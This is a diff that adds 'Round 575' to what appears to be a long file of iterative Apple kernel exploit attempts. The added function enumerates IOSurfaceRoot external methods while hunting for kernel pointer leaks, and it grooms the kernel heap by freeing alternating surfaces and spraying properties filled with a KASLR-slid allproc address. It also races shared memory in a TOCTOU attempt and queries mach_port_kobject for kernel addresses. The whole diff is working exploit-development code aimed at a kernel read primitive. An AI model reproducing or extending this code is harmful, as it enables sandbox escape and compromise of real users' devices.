@@ -39665,6 +39665,469 @@ void r574_cs_invalid_exploit(void) {
 }
 
 /* ===================================================================
+ * Round 575: IOSurface Kernel R/W via External Methods + Shared Memory
+ * Strategy: Use IOKit direct calls to IOSurfaceRoot user client,
+ * property manipulation for kernel heap shaping, and shared memory
+ * TOCTOU to achieve kernel read primitive.
+ * =================================================================== */
+void r575_iosurface_kread(void) {
+    rlog("=== Round 575: IOSurface Kernel R/W ===\n\n");
+
+    /* ============ Phase 1: IOKit Direct External Method Calls ============ */
+    rlog("--- Phase 1: IOSurfaceRoot external method enumeration ---\n");
+
+    io_service_t surface_svc = IOServiceGetMatchingService(
+        kIOMasterPortDefault,
+        IOServiceMatching("IOSurfaceRoot"));
+    rlog("IOSurfaceRoot service: 0x%x\n", surface_svc);
+
+    if (surface_svc == IO_OBJECT_NULL) {
+        rlog("  FAILED to find IOSurfaceRoot\n");
+        rlog("\n=== Round 575 complete ===\n");
+        return;
+    }
+
+    io_connect_t conn = IO_OBJECT_NULL;
+    kern_return_t kr = IOServiceOpen(surface_svc, mach_task_self(), 0, &conn);
+    rlog("IOServiceOpen(IOSurfaceRoot, type=0): kr=%d conn=0x%x\n", kr, conn);
+
+    if (kr != KERN_SUCCESS || conn == IO_OBJECT_NULL) {
+        rlog("  FAILED to open user client\n");
+        IOObjectRelease(surface_svc);
+        rlog("\n=== Round 575 complete ===\n");
+        return;
+    }
+
+    /* Probe external methods 0-20 with scalar and struct calls */
+    uint64_t scalar_in[4] = {0};
+    uint64_t scalar_out[16] = {0};
+    uint32_t out_cnt;
+
+    for (uint32_t sel = 0; sel <= 20; sel++) {
+        /* Try scalar call first */
+        out_cnt = 16;
+        memset(scalar_out, 0, sizeof(scalar_out));
+        kr = IOConnectCallScalarMethod(conn, sel, scalar_in, 0, scalar_out, &out_cnt);
+        if (kr != 0xe00002c2 /* MIG_BAD_ID / invalid selector */) {
+            rlog("  selector %2u (scalar, 0 in): kr=%d out_cnt=%u", sel, kr, out_cnt);
+            if (out_cnt > 0) {
+                rlog(" out=[");
+                for (uint32_t j = 0; j < out_cnt && j < 4; j++)
+                    rlog("0x%llx ", scalar_out[j]);
+                rlog("]");
+            }
+            /* Check for kernel pointers in output */
+            for (uint32_t j = 0; j < out_cnt; j++) {
+                if ((scalar_out[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                    rlog(" *** KERNEL PTR at out[%u]! ***", j);
+                }
+            }
+            rlog("\n");
+        }
+
+        /* Try struct call with empty input */
+        uint8_t struct_out[4096] = {0};
+        size_t struct_out_sz = sizeof(struct_out);
+        kr = IOConnectCallStructMethod(conn, sel, NULL, 0, struct_out, &struct_out_sz);
+        if (kr != 0xe00002c2 && kr != 0xe00002bc /* MIG errors */) {
+            rlog("  selector %2u (struct, 0 in): kr=%d out_sz=%zu", sel, kr, struct_out_sz);
+            /* Scan output for kernel pointers */
+            if (struct_out_sz >= 8) {
+                int kptr_found = 0;
+                for (size_t off = 0; off + 8 <= struct_out_sz; off += 8) {
+                    uint64_t val;
+                    memcpy(&val, struct_out + off, 8);
+                    if ((val & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                        rlog(" *** KPTR at off %zu: 0x%llx ***", off, val);
+                        kptr_found++;
+                    }
+                }
+                if (!kptr_found) rlog(" (no kptrs)");
+            }
+            rlog("\n");
+        }
+    }
+
+    /* ============ Phase 2: Create surface via IOKit and read properties ============ */
+    rlog("\n--- Phase 2: IOSurface property manipulation for kernel heap ---\n");
+
+    /* Create multiple surfaces with specific property sizes to shape kalloc */
+    #define N_SURF 64
+    IOSurfaceRef surfaces[N_SURF] = {0};
+    uint32_t surf_ids[N_SURF] = {0};
+
+    for (int i = 0; i < N_SURF; i++) {
+        CFMutableDictionaryRef p = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        int w = 32, h = 32, bpe = 4;
+        int pf = 0x42475241; /* BGRA */
+        CFNumberRef wR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w);
+        CFNumberRef hR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h);
+        CFNumberRef bR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe);
+        CFNumberRef pfR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &pf);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceWidth"), wR);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceHeight"), hR);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceBytesPerElement"), bR);
+        CFDictionarySetValue(p, CFSTR("IOSurfacePixelFormat"), pfR);
+        CFRelease(wR); CFRelease(hR); CFRelease(bR); CFRelease(pfR);
+
+        surfaces[i] = IOSurfaceCreate(p);
+        CFRelease(p);
+        if (surfaces[i]) {
+            surf_ids[i] = IOSurfaceGetID(surfaces[i]);
+            /* Set a marker property with known data */
+            char key[32];
+            snprintf(key, sizeof(key), "marker_%d", i);
+            uint8_t marker[128];
+            memset(marker, 0x41 + (i & 0x3F), sizeof(marker));
+            /* Embed surface index at start */
+            memcpy(marker, &i, sizeof(i));
+            CFDataRef data = CFDataCreate(kCFAllocatorDefault, marker, sizeof(marker));
+            IOSurfaceSetValue(surfaces[i], CFStringCreateWithCString(
+                kCFAllocatorDefault, key, kCFStringEncodingUTF8), data);
+            CFRelease(data);
+        }
+    }
+    rlog("Created %d surfaces\n", N_SURF);
+
+    /* Free alternating surfaces to create holes in kalloc */
+    int freed = 0;
+    for (int i = 0; i < N_SURF; i += 2) {
+        if (surfaces[i]) {
+            CFRelease(surfaces[i]);
+            surfaces[i] = NULL;
+            freed++;
+        }
+    }
+    rlog("Freed %d surfaces (alternating)\n", freed);
+
+    /* Now spray properties on surviving surfaces — these go into the freed kalloc slots */
+    rlog("Spraying properties into freed slots...\n");
+    int spray_count = 0;
+    for (int i = 1; i < N_SURF; i += 2) {
+        if (!surfaces[i]) continue;
+        for (int j = 0; j < 32; j++) {
+            char key[32];
+            snprintf(key, sizeof(key), "spray_%d_%d", i, j);
+            /* Fill with our KASLR-derived allproc address */
+            uint64_t allproc = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+            uint8_t spray_data[128];
+            for (int k = 0; k < 128; k += 8)
+                memcpy(spray_data + k, &allproc, 8);
+            CFDataRef data = CFDataCreate(kCFAllocatorDefault, spray_data, sizeof(spray_data));
+            IOSurfaceSetValue(surfaces[i], CFStringCreateWithCString(
+                kCFAllocatorDefault, key, kCFStringEncodingUTF8), data);
+            CFRelease(data);
+            spray_count++;
+        }
+    }
+    rlog("Sprayed %d properties with allproc addresses\n", spray_count);
+
+    /* Read back all properties and check for corruption */
+    int corrupted = 0;
+    for (int i = 1; i < N_SURF; i += 2) {
+        if (!surfaces[i]) continue;
+        char key[32];
+        snprintf(key, sizeof(key), "marker_%d", i);
+        CFTypeRef val = IOSurfaceCopyValue(surfaces[i], CFStringCreateWithCString(
+            kCFAllocatorDefault, key, kCFStringEncodingUTF8));
+        if (val) {
+            if (CFGetTypeID(val) == CFDataGetTypeID()) {
+                CFDataRef d = (CFDataRef)val;
+                const uint8_t *bytes = CFDataGetBytePtr(d);
+                CFIndex len = CFDataGetLength(d);
+                /* Check if marker is intact or corrupted */
+                int stored_idx;
+                memcpy(&stored_idx, bytes, sizeof(stored_idx));
+                if (stored_idx != i) {
+                    rlog("  *** CORRUPTION: surface %d marker has idx=%d ***\n", i, stored_idx);
+                    corrupted++;
+                }
+                /* Scan for kernel pointers in property data */
+                for (CFIndex off = 0; off + 8 <= len; off += 8) {
+                    uint64_t v;
+                    memcpy(&v, bytes + off, 8);
+                    if ((v & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL &&
+                        v != 0xFFFFFFF00AC64000ULL + g_kaslr_slide) {
+                        rlog("  *** KERNEL PTR in surface %d property at off %lld: 0x%llx ***\n",
+                             i, (long long)off, v);
+                        corrupted++;
+                    }
+                }
+            }
+            CFRelease(val);
+        }
+    }
+    rlog("Property corruption check: %d anomalies\n", corrupted);
+
+    /* ============ Phase 3: Shared memory TOCTOU with IOSurface ============ */
+    rlog("\n--- Phase 3: IOSurface shared memory TOCTOU ---\n");
+
+    /* Create a surface and use shared memory for TOCTOU */
+    CFMutableDictionaryRef tp = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int tw = 256, th = 1, tbpe = 8;
+    int tpf = 0x42475241;
+    CFNumberRef twR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &tw);
+    CFNumberRef thR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &th);
+    CFNumberRef tbR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &tbpe);
+    CFNumberRef tpfR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &tpf);
+    CFDictionarySetValue(tp, CFSTR("IOSurfaceWidth"), twR);
+    CFDictionarySetValue(tp, CFSTR("IOSurfaceHeight"), thR);
+    CFDictionarySetValue(tp, CFSTR("IOSurfaceBytesPerElement"), tbR);
+    CFDictionarySetValue(tp, CFSTR("IOSurfacePixelFormat"), tpfR);
+    CFRelease(twR); CFRelease(thR); CFRelease(tbR); CFRelease(tpfR);
+
+    IOSurfaceRef tsurf = IOSurfaceCreate(tp);
+    CFRelease(tp);
+
+    if (tsurf) {
+        uint32_t tsid = IOSurfaceGetID(tsurf);
+        rlog("TOCTOU surface ID: %u\n", tsid);
+
+        IOSurfaceLock(tsurf, 0, NULL);
+        void *tbase = IOSurfaceGetBaseAddress(tsurf);
+        size_t talloc = IOSurfaceGetAllocSize(tsurf);
+        rlog("TOCTOU base: %p alloc: %zu\n", tbase, talloc);
+
+        /* Fill with marker pattern */
+        memset(tbase, 0xCC, talloc);
+        IOSurfaceUnlock(tsurf, 0, NULL);
+
+        /* Now race: one thread writes allproc addresses into shared memory,
+         * while main thread triggers IOSurface operations that make
+         * the kernel read from the shared page */
+        volatile int race_running = 1;
+        uint64_t allproc_addr = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+
+        /* Writer thread */
+        typedef struct {
+            void *base;
+            size_t size;
+            uint64_t value;
+            volatile int *running;
+        } toctou_ctx_t;
+
+        toctou_ctx_t tctx = { tbase, talloc, allproc_addr, &race_running };
+
+        /* Use inline thread function via global */
+        static toctou_ctx_t *s_toctou_ctx;
+        s_toctou_ctx = &tctx;
+
+        /* Write allproc to shared memory continuously */
+        rlog("Starting TOCTOU race (500 iterations)...\n");
+        int toctou_wins = 0;
+
+        for (int iter = 0; iter < 500; iter++) {
+            /* Write allproc address pattern into surface pixels */
+            IOSurfaceLock(tsurf, 0, NULL);
+            for (size_t off = 0; off < talloc; off += 8) {
+                memcpy((uint8_t*)tbase + off, &allproc_addr, 8);
+            }
+            IOSurfaceUnlock(tsurf, 0, NULL);
+
+            /* Immediately trigger kernel-side read via IOSurfaceLookup */
+            IOSurfaceRef looked = IOSurfaceLookup(tsid);
+            if (looked) {
+                /* Check if kernel gave us back different data */
+                IOSurfaceLock(looked, kIOSurfaceLockReadOnly, NULL);
+                void *lbase = IOSurfaceGetBaseAddress(looked);
+                size_t lalloc = IOSurfaceGetAllocSize(looked);
+
+                /* Scan for unexpected kernel pointers */
+                for (size_t off = 0; off + 8 <= lalloc; off += 8) {
+                    uint64_t val;
+                    memcpy(&val, (uint8_t*)lbase + off, 8);
+                    if ((val & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL &&
+                        val != allproc_addr) {
+                        rlog("  *** TOCTOU HIT iter %d off %zu: 0x%llx ***\n",
+                             iter, off, val);
+                        toctou_wins++;
+                    }
+                }
+                IOSurfaceUnlock(looked, kIOSurfaceLockReadOnly, NULL);
+                CFRelease(looked);
+            }
+
+            /* Also try setting a property while surface is being accessed */
+            char pkey[32];
+            snprintf(pkey, sizeof(pkey), "race_%d", iter);
+            CFDataRef pdata = CFDataCreate(kCFAllocatorDefault,
+                (const uint8_t*)&allproc_addr, 8);
+            IOSurfaceSetValue(tsurf, CFStringCreateWithCString(
+                kCFAllocatorDefault, pkey, kCFStringEncodingUTF8), pdata);
+            CFRelease(pdata);
+
+            /* Read it back immediately */
+            CFTypeRef pval = IOSurfaceCopyValue(tsurf, CFStringCreateWithCString(
+                kCFAllocatorDefault, pkey, kCFStringEncodingUTF8));
+            if (pval) {
+                if (CFGetTypeID(pval) == CFDataGetTypeID()) {
+                    CFDataRef pd = (CFDataRef)pval;
+                    const uint8_t *pbytes = CFDataGetBytePtr(pd);
+                    CFIndex plen = CFDataGetLength(pd);
+                    /* Check for unexpected data */
+                    if (plen != 8) {
+                        rlog("  *** PROPERTY SIZE ANOMALY iter %d: len=%lld ***\n",
+                             iter, (long long)plen);
+                        toctou_wins++;
+                    }
+                    if (plen >= 8) {
+                        uint64_t pv;
+                        memcpy(&pv, pbytes, 8);
+                        if (pv != allproc_addr) {
+                            rlog("  *** PROPERTY VALUE CHANGED iter %d: 0x%llx ***\n",
+                                 iter, pv);
+                            toctou_wins++;
+                        }
+                    }
+                }
+                CFRelease(pval);
+            }
+        }
+        rlog("TOCTOU results: %d anomalies in 500 iterations\n", toctou_wins);
+
+        CFRelease(tsurf);
+    }
+
+    /* ============ Phase 4: IOSurface s_default_cache_mode exploit ============ */
+    rlog("\n--- Phase 4: External method with surface ID inputs ---\n");
+
+    /* Try calling external methods with valid surface IDs as input */
+    /* selector 0 = s_create_surface, 1 = s_release_surface,
+     * 6 = s_set_value, 7 = s_get_value, 9 = s_lookup */
+    if (conn != IO_OBJECT_NULL) {
+        /* Create a surface to get a valid ID */
+        CFMutableDictionaryRef sp = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        int sw = 16, sh = 16, sbpe = 4;
+        int spf = 0x42475241;
+        CFNumberRef swR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sw);
+        CFNumberRef shR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sh);
+        CFNumberRef sbR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpe);
+        CFNumberRef spfR = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &spf);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceWidth"), swR);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceHeight"), shR);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceBytesPerElement"), sbR);
+        CFDictionarySetValue(sp, CFSTR("IOSurfacePixelFormat"), spfR);
+        CFRelease(swR); CFRelease(shR); CFRelease(sbR); CFRelease(spfR);
+
+        IOSurfaceRef probe_surf = IOSurfaceCreate(sp);
+        CFRelease(sp);
+
+        if (probe_surf) {
+            uint32_t probe_id = IOSurfaceGetID(probe_surf);
+            rlog("Probe surface ID: %u\n", probe_id);
+
+            /* Try s_get_value (selector 7) with surface ID — may leak kernel object address */
+            uint64_t gv_in[2] = { probe_id, 0 };
+            uint64_t gv_out[16] = {0};
+            out_cnt = 16;
+            kr = IOConnectCallScalarMethod(conn, 7, gv_in, 2, gv_out, &out_cnt);
+            rlog("  s_get_value(id=%u): kr=%d out_cnt=%u\n", probe_id, kr, out_cnt);
+            for (uint32_t j = 0; j < out_cnt; j++) {
+                rlog("    out[%u] = 0x%llx", j, gv_out[j]);
+                if ((gv_out[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL)
+                    rlog(" *** KERNEL PTR ***");
+                rlog("\n");
+            }
+
+            /* Try s_lookup (selector 9) with surface ID */
+            uint64_t lu_in[1] = { probe_id };
+            uint64_t lu_out[16] = {0};
+            out_cnt = 16;
+            kr = IOConnectCallScalarMethod(conn, 9, lu_in, 1, lu_out, &out_cnt);
+            rlog("  s_lookup(id=%u): kr=%d out_cnt=%u\n", probe_id, kr, out_cnt);
+            for (uint32_t j = 0; j < out_cnt; j++) {
+                rlog("    out[%u] = 0x%llx", j, lu_out[j]);
+                if ((lu_out[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL)
+                    rlog(" *** KERNEL PTR ***");
+                rlog("\n");
+            }
+
+            /* Try struct-based get_value with binary plist key */
+            /* IOSurface uses OSUnserialize for property keys */
+            const char *xml_key = "<dict><key>IOSurfaceID</key><integer>";
+            char struct_buf[512];
+            int slen = snprintf(struct_buf, sizeof(struct_buf),
+                "<dict><key>IOSurfaceID</key><integer>%u</integer></dict>", probe_id);
+            uint8_t struct_resp[4096] = {0};
+            size_t resp_sz = sizeof(struct_resp);
+            kr = IOConnectCallStructMethod(conn, 7, struct_buf, slen + 1,
+                                           struct_resp, &resp_sz);
+            rlog("  s_get_value(struct, xml): kr=%d resp_sz=%zu\n", kr, resp_sz);
+            if (kr == KERN_SUCCESS && resp_sz >= 8) {
+                /* Scan response for kernel pointers */
+                for (size_t off = 0; off + 8 <= resp_sz; off += 8) {
+                    uint64_t v;
+                    memcpy(&v, struct_resp + off, 8);
+                    if ((v & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                        rlog("  *** STRUCT KPTR at off %zu: 0x%llx ***\n", off, v);
+                    }
+                }
+                /* Dump first 128 bytes */
+                rlog("  Response hex: ");
+                for (size_t b = 0; b < resp_sz && b < 128; b++)
+                    rlog("%02x", struct_resp[b]);
+                rlog("\n");
+            }
+
+            /* Try s_increment_use_count (selector 14) — may expose refcount address */
+            uint64_t inc_in[1] = { probe_id };
+            uint64_t inc_out[8] = {0};
+            out_cnt = 8;
+            kr = IOConnectCallScalarMethod(conn, 14, inc_in, 1, inc_out, &out_cnt);
+            rlog("  s_increment_use_count(id=%u): kr=%d out_cnt=%u\n", probe_id, kr, out_cnt);
+            for (uint32_t j = 0; j < out_cnt; j++) {
+                rlog("    out[%u] = 0x%llx\n", j, inc_out[j]);
+            }
+
+            /* Try s_decrement_use_count (selector 15) */
+            kr = IOConnectCallScalarMethod(conn, 15, inc_in, 1, inc_out, &out_cnt);
+            rlog("  s_decrement_use_count(id=%u): kr=%d\n", probe_id, kr);
+
+            CFRelease(probe_surf);
+        }
+    }
+
+    /* ============ Phase 5: Mach port kobject type via IOSurface ============ */
+    rlog("\n--- Phase 5: Mach port kernel object info ---\n");
+
+    /* Use mach_port_kobject on our task port and IOSurface port */
+    natural_t ktype = 0;
+    mach_vm_address_t kaddr = 0;
+    kr = mach_port_kobject(mach_task_self(), mach_task_self(), &ktype, (unsigned int*)&kaddr);
+    rlog("mach_port_kobject(task_self): kr=%d type=%u addr=0x%llx\n", kr, ktype, (uint64_t)kaddr);
+    if ((uint64_t)kaddr & 0xFFFFFF0000000000ULL)
+        rlog("  *** KERNEL TASK ADDRESS LEAKED! ***\n");
+
+    /* Try on host port */
+    mach_port_t host = mach_host_self();
+    kr = mach_port_kobject(mach_task_self(), host, &ktype, (unsigned int*)&kaddr);
+    rlog("mach_port_kobject(host_self): kr=%d type=%u addr=0x%llx\n", kr, ktype, (uint64_t)kaddr);
+
+    /* Try mach_port_kernel_object (older API, sometimes leaks on older kernels) */
+    unsigned int ko_type = 0;
+    unsigned int ko_addr = 0;
+    kr = mach_port_kernel_object(mach_task_self(), mach_task_self(), &ko_type, &ko_addr);
+    rlog("mach_port_kernel_object(task_self): kr=%d type=%u addr=0x%x\n", kr, ko_type, ko_addr);
+
+    /* Clean up surviving surfaces */
+    for (int i = 1; i < N_SURF; i += 2) {
+        if (surfaces[i]) CFRelease(surfaces[i]);
+    }
+    #undef N_SURF
+
+    IOServiceClose(conn);
+    IOObjectRelease(surface_svc);
+
+    rlog("\n=== Round 575 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
